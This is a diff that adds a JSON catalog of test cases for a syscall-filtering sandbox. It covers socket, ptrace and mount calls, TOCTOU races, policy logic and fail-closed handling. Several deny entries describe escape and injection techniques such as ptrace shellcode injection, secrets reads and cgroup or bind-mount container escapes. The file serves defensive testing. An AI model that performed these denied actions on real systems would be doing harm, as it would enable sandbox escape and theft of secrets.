+          "args": { "domain": 31, "type": 1, "protocol": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "vsock": {
+          "id": "SOCK-012",
+          "category": "argument_variation",
+          "description": "AF_VSOCK — libkrun TSI networking, may need allowance",
+          "args": { "domain": 40, "type": 1, "protocol": 0 },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "type_with_flags": {
+          "id": "SOCK-013",
+          "category": "edge_case",
+          "description": "Type with SOCK_NONBLOCK|SOCK_CLOEXEC flags — must mask with 0xF",
+          "args": { "domain": 2, "type": 2049, "protocol": 6, "note": "1 | 0x800 = SOCK_STREAM | SOCK_NONBLOCK" },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "invalid_domain": {
+          "id": "SOCK-014",
+          "category": "edge_case",
+          "description": "Invalid/unknown domain number",
+          "args": { "domain": 999, "type": 1, "protocol": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "type_cloexec": {
+          "id": "SOCK-015",
+          "category": "edge_case",
+          "description": "SOCK_CLOEXEC flag (0x80000) in type field",
+          "args": { "domain": 2, "type": 524289, "protocol": 6, "note": "1 | 0x80000" },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "protocol_mismatch": {
+          "id": "SOCK-016",
+          "category": "edge_case",
+          "description": "Protocol mismatch — still evaluate policy",
+          "args": { "domain": 2, "type": 1, "protocol": 17, "note": "SOCK_STREAM + IPPROTO_UDP" },
+          "expected_action": "policy_dependent",
+          "threat": null
+        }
+      }
+    },
+    "ptrace": {
+      "nr_x86_64": 101,
+      "nr_aarch64": 117,
+      "signature": "long ptrace(enum __ptrace_request request, pid_t pid, void *addr, void *data)",
+      "requires_mem_read": false,
+      "events": {
+        "traceme": {
+          "id": "PTRC-001",
+          "category": "argument_variation",
+          "description": "PTRACE_TRACEME — request to be traced / anti-debug",
+          "args": { "request": 0, "pid": 0 },
+          "expected_action": "policy_dependent",
+          "threat": "T1622"
+        },
+        "attach": {
+          "id": "PTRC-002",
+          "category": "security",
+          "severity": "critical",
+          "description": "PTRACE_ATTACH — attach to process",
+          "args": { "request": 16, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": "T1055.008"
+        },
+        "seize": {
+          "id": "PTRC-003",
+          "category": "security",
+          "severity": "critical",
+          "description": "PTRACE_SEIZE — stealthier attach (no SIGSTOP)",
+          "args": { "request": 16902, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": "T1055.008"
+        },
+        "peektext": {
+          "id": "PTRC-004",
+          "category": "security",
+          "severity": "high",
+          "description": "PTRACE_PEEKTEXT — read code segment",
+          "args": { "request": 1, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": "T1055"
+        },
+        "peekdata": {
+          "id": "PTRC-005",
+          "category": "security",
+          "severity": "high",
+          "description": "PTRACE_PEEKDATA — secrets extraction from data segment",
+          "args": { "request": 2, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": "T1003"
+        },
+        "poketext": {
+          "id": "PTRC-006",
+          "category": "security",
+          "severity": "critical",
+          "description": "PTRACE_POKETEXT — shellcode injection into code",
+          "args": { "request": 4, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": "T1055.008"
+        },
+        "pokedata": {
+          "id": "PTRC-007",
+          "category": "security",
+          "severity": "critical",
+          "description": "PTRACE_POKEDATA — data segment injection",
+          "args": { "request": 5, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": "T1055"
+        },
+        "setregs": {
+          "id": "PTRC-008",
+          "category": "security",
+          "severity": "critical",
+          "description": "PTRACE_SETREGS — redirect execution (change RIP/PC)",
+          "args": { "request": 13, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": "T1055.008"
+        },
+        "setregset": {
+          "id": "PTRC-009",
+          "category": "security",
+          "severity": "critical",
+          "description": "PTRACE_SETREGSET — modern register write",
+          "args": { "request": 16901, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": "T1055.008"
+        },
+        "getregs": {
+          "id": "PTRC-010",
+          "category": "security",
+          "severity": "medium",
+          "description": "PTRACE_GETREGS — register read",
+          "args": { "request": 12, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": "T1055"
+        },
+        "syscall_intercept": {
+          "id": "PTRC-011",
+          "category": "security",
+          "severity": "critical",
+          "description": "PTRACE_SYSCALL — intercept target's syscalls",
+          "args": { "request": 24, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": "T1055"
+        },
+        "singlestep": {
+          "id": "PTRC-012",
+          "category": "security",
+          "severity": "high",
+          "description": "PTRACE_SINGLESTEP — instruction-level control",
+          "args": { "request": 9, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": "T1055"
+        },
+        "target_pid1": {
+          "id": "PTRC-013",
+          "category": "security",
+          "severity": "critical",
+          "description": "Targeting PID 1 (sentinel) — escape attempt",
+          "args": { "request": 16, "pid": 1 },
+          "expected_action": "deny",
+          "threat": "T1611"
+        },
+        "target_pid_zero_non_traceme": {
+          "id": "PTRC-014",
+          "category": "edge_case",
+          "description": "pid=0 with non-TRACEME request",
+          "args": { "request": 16, "pid": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "nonexistent_pid": {
+          "id": "PTRC-015",
+          "category": "edge_case",
+          "description": "Nonexistent PID — still evaluate policy",
+          "args": { "request": 16, "pid": 99999 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "detach": {
+          "id": "PTRC-016",
+          "category": "argument_variation",
+          "description": "PTRACE_DETACH — cleanup after injection",
+          "args": { "request": 17, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "cont": {
+          "id": "PTRC-017",
+          "category": "argument_variation",
+          "description": "PTRACE_CONT — continue execution",
+          "args": { "request": 7, "pid": 1234 },
+          "expected_action": "deny",
+          "threat": null
+        }
+      }
+    },
+    "mount": {
+      "nr_x86_64": 165,
+      "nr_aarch64": 40,
+      "signature": "int mount(const char *source, const char *target, const char *filesystemtype, unsigned long mountflags, const void *data)",
+      "requires_mem_read": true,
+      "events": {
+        "proc": {
+          "id": "MNT-001",
+          "category": "security",
+          "severity": "critical",
+          "description": "Mount proc — host info exposure, escape vector",
+          "args": { "source": "proc", "target": "/proc", "fstype": "proc", "flags": 0 },
+          "expected_action": "deny",
+          "threat": "T1611"
+        },
+        "sysfs": {
+          "id": "MNT-002",
+          "category": "security",
+          "severity": "high",
+          "description": "Mount sysfs — kernel parameter access",
+          "args": { "source": "sysfs", "target": "/sys", "fstype": "sysfs", "flags": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "cgroup": {
+          "id": "MNT-003",
+          "category": "security",
+          "severity": "critical",
+          "description": "Mount cgroup — escape vector (CVE-2022-0492)",
+          "args": { "source": "cgroup2", "target": "/sys/fs/cgroup", "fstype": "cgroup2", "flags": 0 },
+          "expected_action": "deny",
+          "threat": "T1611"
+        },
+        "debugfs": {
+          "id": "MNT-004",
+          "category": "security",
+          "severity": "critical",
+          "description": "Mount debugfs — kernel debug interface",
+          "args": { "source": "debugfs", "target": "/sys/kernel/debug", "fstype": "debugfs", "flags": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "tracefs": {
+          "id": "MNT-005",
+          "category": "security",
+          "severity": "high",
+          "description": "Mount tracefs — kernel tracing",
+          "args": { "source": "tracefs", "target": "/sys/kernel/tracing", "fstype": "tracefs", "flags": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "bpf": {
+          "id": "MNT-006",
+          "category": "security",
+          "severity": "high",
+          "description": "Mount bpf — eBPF program persistence",
+          "args": { "source": "bpf", "target": "/sys/fs/bpf", "fstype": "bpf", "flags": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "tmpfs": {
+          "id": "MNT-007",
+          "category": "argument_variation",
+          "description": "Mount tmpfs — hidden writable areas",
+          "args": { "source": "tmpfs", "target": "/tmp", "fstype": "tmpfs", "flags": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "bind_mount": {
+          "id": "MNT-008",
+          "category": "security",
+          "severity": "critical",
+          "description": "Bind mount — expose host paths",
+          "args": { "source": "/host/etc", "target": "/mnt", "fstype": null, "flags": 4096 },
+          "expected_action": "deny",
+          "threat": "T1006"
+        },
+        "remount_rw": {
+          "id": "MNT-009",
+          "category": "security",
+          "severity": "critical",
+          "description": "Remount read-only to read-write",
+          "args": { "source": null, "target": "/", "fstype": null, "flags": 32, "note": "MS_REMOUNT without MS_RDONLY" },
+          "expected_action": "deny",
+          "threat": "T1222"
+        },
+        "move_mount": {
+          "id": "MNT-010",
+          "category": "security",
+          "severity": "high",
+          "description": "Move mountpoint — filesystem topology manipulation",
+          "args": { "source": "/mnt/a", "target": "/mnt/b", "fstype": null, "flags": 8192 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "block_device": {
+          "id": "MNT-011",
+          "category": "security",
+          "severity": "critical",
+          "description": "Mount block device — direct disk access",
+          "args": { "source": "/dev/sda1", "target": "/mnt", "fstype": "ext4", "flags": 0 },
+          "expected_action": "deny",
+          "threat": "T1006"
+        },
+        "nfs": {
+          "id": "MNT-012",
+          "category": "security",
+          "severity": "high",
+          "description": "NFS mount — remote data access",
+          "args": { "source": "10.0.0.1:/exports", "target": "/mnt/nfs", "fstype": "nfs", "flags": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "overlayfs": {
+          "id": "MNT-013",
+          "category": "security",
+          "severity": "high",
+          "description": "Overlay filesystem — hide changes",
+          "args": { "source": "overlay", "target": "/merged", "fstype": "overlay", "flags": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "securityfs": {
+          "id": "MNT-014",
+          "category": "security",
+          "severity": "high",
+          "description": "Mount securityfs — LSM interface",
+          "args": { "source": "securityfs", "target": "/sys/kernel/security", "fstype": "securityfs", "flags": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "null_source": {
+          "id": "MNT-015",
+          "category": "edge_case",
+          "description": "NULL source — valid for some pseudo-filesystems",
+          "args": { "source_ptr": 0, "target": "/proc", "fstype": "proc" },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "null_fstype": {
+          "id": "MNT-016",
+          "category": "edge_case",
+          "description": "NULL fstype — valid for bind/move/remount",
+          "args": { "source": "/a", "target": "/b", "fstype_ptr": 0, "flags": 4096 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "null_target": {
+          "id": "MNT-017",
+          "category": "edge_case",
+          "description": "NULL target — kernel EFAULT",
+          "args": { "target_ptr": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "missing_nosuid_noexec": {
+          "id": "MNT-018",
+          "category": "security",
+          "severity": "medium",
+          "description": "Mount without MS_NOSUID|MS_NOEXEC — enables SUID/exec",
+          "args": { "flags": 0, "note": "Missing security flags" },
+          "expected_action": "deny",
+          "threat": "T1548"
+        }
+      }
+    }
+  },
+  "cross_cutting": {
+    "toctou": {
+      "events": {
+        "process_exit_during_read": {
+          "id": "XCUT-001",
+          "category": "edge_case",
+          "description": "Process exits after notification but before mem read",
+          "expected_behavior": "NOTIF_ID_VALID returns false, deny"
+        },
+        "process_exec_during_inspection": {
+          "id": "XCUT-002",
+          "category": "edge_case",
+          "description": "Process calls execve during inspection of different notification",
+          "expected_behavior": "Cookie validation catches, deny"
+        },
+        "symlink_target_changes": {
+          "id": "XCUT-003",
+          "category": "edge_case",
+          "description": "Symlink target changes between read and execution",
+          "expected_behavior": "Known limitation, mitigate with pidfd_getfd"
+        },
+        "concurrent_trapped_syscalls": {
+          "id": "XCUT-004",
+          "category": "edge_case",
+          "description": "Multiple threads issue trapped syscalls simultaneously",
+          "expected_behavior": "Event loop handles each independently"
+        }
+      }
+    },
+    "policy_evaluation": {
+      "events": {
+        "first_match_wins": {
+          "id": "XCUT-005",
+          "category": "logic",
+          "description": "First matching rule takes precedence"
+        },
+        "default_deny": {
+          "id": "XCUT-006",
+          "category": "logic",
+          "description": "No rule matches + default_action: deny → deny"
+        },
+        "default_allow": {
+          "id": "XCUT-007",
+          "category": "logic",
+          "description": "No rule matches + default_action: allow → allow"
+        },
+        "glob_matching": {
+          "id": "XCUT-008",
+          "category": "logic",
+          "description": "Glob pattern matching (/app/*, /tmp/**)"
+        },
+        "cidr_matching": {
+          "id": "XCUT-009",
+          "category": "logic",
+          "description": "CIDR matching (10.0.0.0/8, ::1/128)"
+        },
+        "empty_rules": {
+          "id": "XCUT-010",
+          "category": "logic",
+          "description": "Only default_action, no rules"
+        },
+        "overlapping_rules": {
+          "id": "XCUT-011",
+          "category": "logic",
+          "description": "Overlapping rules — first match wins"
+        }
+      }
+    },
+    "performance": {
+      "events": {
+        "syscall_flood": {
+          "id": "XCUT-012",
+          "category": "performance",
+          "description": "Flood of trapped syscalls — measure latency"
+        },
+        "large_argv": {
+          "id": "XCUT-013",
+          "category": "performance",
+          "description": "Extremely large argv (execve) — cap reading"
+        },
+        "deep_path": {
+          "id": "XCUT-014",
+          "category": "performance",
+          "description": "Deeply nested path (1000+ components)"
+        },
+        "concurrent_connects": {
+          "id": "XCUT-015",
+          "category": "performance",
+          "description": "Hundreds of simultaneous connect() calls"
+        }
+      }
+    },
+    "fail_closed": {
+      "events": {
+        "sentinel_oom_killed": {
+          "id": "XCUT-016",
+          "category": "security",
+          "severity": "critical",
+          "description": "Sentinel OOM-killed — child must die"
+        },
+        "sentinel_panic": {
+          "id": "XCUT-017",
+          "category": "security",
+          "severity": "critical",
+          "description": "Sentinel panic — child must die"
+        },
+        "notify_fd_closed": {
+          "id": "XCUT-018",
+          "category": "security",
+          "severity": "critical",
+          "description": "Notify fd closed unexpectedly — pending notifications killed"
+        }
+      }
+    },
+    "logging": {
+      "events": {
+        "json_format_valid": {
+          "id": "XCUT-019",
+          "category": "logic",
+          "description": "Log output is valid JSON per line"
+        },
+        "timestamp_iso8601": {
+          "id": "XCUT-020",
+          "category": "logic",
+          "description": "Timestamp is valid ISO 8601"
+        },
+        "all_fields_present": {
+          "id": "XCUT-021",
+          "category": "logic",
+          "description": "All required fields present in log event"
+        },
+        "optional_fields_omitted": {
+          "id": "XCUT-022",
+          "category": "logic",
+          "description": "Optional fields omitted (not null) when None"
+        }
+      }
+    }
+  }
+}
